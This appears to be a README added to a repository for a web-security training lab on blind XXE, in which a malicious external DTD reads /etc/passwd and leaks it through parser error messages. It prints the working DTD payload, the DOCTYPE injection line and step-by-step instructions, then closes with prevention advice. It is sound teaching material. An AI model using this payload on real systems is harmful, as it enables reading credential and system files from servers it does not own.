@@ -1,0 +1,121 @@
+==================================================
+XXE Lab 3: Exploiting Blind XXE to Retrieve Data via Error Messages
+==================================================
+
+=======================
+WHAT THIS LAB IS ABOUT
+=======================
+
+A shopping website has a "Check stock" feature that parses XML. It does not display the parsed result, so normal XXE will not show file contents.
+However, the parser reports errors, and those errors can include text we control.
+We host a malicious DTD on the exploit server that reads /etc/passwd and places it in an invalid file path, then load that DTD from the stock checker.
+
+Goal: trigger an error message that displays the contents of /etc/passwd.
+
+==============================
+HOW THE WEBSITE NORMALLY WORKS
+==============================
+
+When you click "Check stock", the browser sends an XML document with the product and store IDs.
+The server parses the XML and returns the stock result. The parsed values are not shown back to us.
+
+=======================
+ WHAT IS THE PROBLEM
+=======================
+
+The XML parser loads external DTD files and processes the parameter entities in them.
+A parameter entity from an external DTD can read a local file. If its value is then used in a file path, the parser
+fails and includes the path in its error message, which shows the file contents to us.
+
+===========================
+THREE THINGS TO UNDERSTAND
+===========================
+
+Parameter entity (%name;): A declaration that works only inside a DTD. Here it is loaded from an external file, so the server fetches our DTD.
+Nested definition (&#x25;): A percent sign cannot be written directly inside another parameter entity definition. &#x25; is an encoded % that becomes a real % when the DTD is parsed.
+Error-based exfiltration: The entity exfil points to /invalid/<contents of /etc/passwd>. The parser cannot open that path, and its error message repeats the path, so the file contents appear in the error.
+
+======================================
+THE ATTACK
+======================================
+
+The malicious DTD on the exploit server reads the file and builds the invalid path:
+
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'file:///invalid/%file;'>">
+%eval;
+%exfil;
+
+The stock checker's XML loads that DTD with:
+
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "YOUR-DTD-URL"> %xxe;]>
+
+The server loads the DTD, reads /etc/passwd, tries to open file:///invalid/root:x:0:0:..., and fails with an error that contains the file's text.
+
+============================
+HOW TO SOLVE IT MANUALLY
+============================
+
+1. Click "Go to exploit server", paste the malicious DTD into the Body, and click Store.
+2. Click "View exploit" and copy its URL. It ends in /exploit.
+3. Visit a product page, click Check stock, and intercept the POST request in Burp.
+4. Insert the DOCTYPE line that loads your DTD URL, between the XML declaration and the stockCheck element.
+5. Send the request. The error message shows the contents of /etc/passwd, and the lab is solved.
+
+=========================
+HOW TO RUN THE SCRIPT
+=========================
+
+Run the steps in this order:
+
+1. Paste the malicious DTD into the exploit server Body, click Store, and confirm that View exploit shows only the DTD lines.
+2. Run the script: python 03b_xxe_lab.py
+3. When prompted for the lab URL, enter the base URL only, for example https://YOUR-LAB-ID.web-security-academy.net/
+4. When prompted for the DTD URL, enter the URL from View exploit, which ends in /exploit, not the exploit server's root.
+
+The script first checks that the URL serves the DTD. If it doesn't, it stops with a message. Otherwise it sends the XML and searches the response for root:, which is the first line of /etc/passwd.
+
+=========================
+WHAT THIS SCRIPT DOES
+=========================
+
+* It asks for the lab URL and the DTD URL.
+* It fetches the DTD and stops if the URL does not serve it, which catches the most common mistake, using the exploit server's root URL.
+* It builds the XML body with a DOCTYPE that loads the DTD, and sends it to /product/stock.
+* It searches the response for root: and prints the text from that point, or the raw response if the file is not found.
+
+The script does not host the DTD. You host it on the exploit server, because that step is done in the browser.
+
+=============================
+DEBUGGING THE SCRIPT
+=============================
+
+The script went through several failed versions before it worked. The causes were:
+
+1. The DTD URL pointed to the exploit server's root, which returned HTML. The parser reported "must be well-formed" on the first line.
+2. The exploit body still contained the default "Hello, world!", so the DTD was never saved there.
+
+Lesson for the repo: check the input before sending the attack. A URL-check step made the mistake obvious. Also print the raw response when a script can't find the data, rather than changing the logic blindly.
+
+=============================
+WHY THIS HAPPENS
+=============================
+
+The XML parser fetches and processes external DTDs, and it includes the file path in its error output.
+The attacker never sees a normal response, but the error carries the data out.
+
+=============================
+HOW TO PREVENT THIS
+=============================
+
+Disable DTD processing and external entity resolution in the XML parser.
+Do not show raw parser errors to users. Log them on the server and return a generic error.
+Prefer data formats such as JSON when the application does not need XML.
+
+=============================
+ KEY POINTS TO REMEMBER
+=============================
+Blind XXE can still leak data through error messages when the parser reports the value it failed on.
+Loading an external DTD is enough to exploit XXE, even when the normal response shows nothing.
+Turn off DTD processing rather than filtering the input.
+Check the inputs before sending an attack, and print the raw response when extraction fails.
